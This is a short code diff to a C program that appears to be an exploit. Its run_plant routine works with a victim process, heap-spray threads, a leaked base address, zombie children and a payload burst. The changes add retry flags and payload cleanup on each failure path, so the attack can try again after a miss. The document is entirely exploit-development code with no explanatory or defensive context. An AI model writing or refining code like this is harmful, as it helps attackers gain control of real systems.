@@ -1292,6 +1292,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         kill(T, SIGKILL);
         waitpid(T, NULL, 0);
         logf("[-] plant%d victim not captured (recs=%d)\n", tag, nrec);
+        res->retry = 1;
         return;
     }
     {
@@ -1309,6 +1310,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             waitpid(T, NULL, 0);
             logf("[-] plant%d bad base=%#llx ns=%d np=%d recs=%d\n",
                  tag, base, ns, np, nrec);
+            res->retry = 1;
             return;
         }
         g_base = base;
@@ -1331,6 +1333,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         kill(T, SIGKILL);
         waitpid(T, NULL, 0);
         logf("[-] plant%d victim index missing (kept=%d)\n", tag, nkeep);
+        res->retry = 1;
         return;
     }
     V = kept[VICTIM_IDX];
@@ -1476,8 +1479,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
         for (int i = 0; i < SPRAY_THREADS; i++)
             pthread_join(th[i], NULL);
         trace_stop();
-        logf("[-] plant%d no zombie; holding child\n", tag);
+        logf("[-] plant%d no zombie; holding child, retryable\n", tag);
         g_held++;
+        res->retry = 1;
         return;
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
@@ -1572,8 +1576,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
          tag, free_seen, hit, now_ms() - t1);
     if (!hit)
     {
-        logf("[-] plant%d burst missed; holding zombie\n", tag);
+        logf("[-] plant%d burst missed; holding zombie, retryable\n", tag);
         g_held++;
+        res->retry = 1;
+        free(payload);
+        payload = NULL;
         return;
     }
 
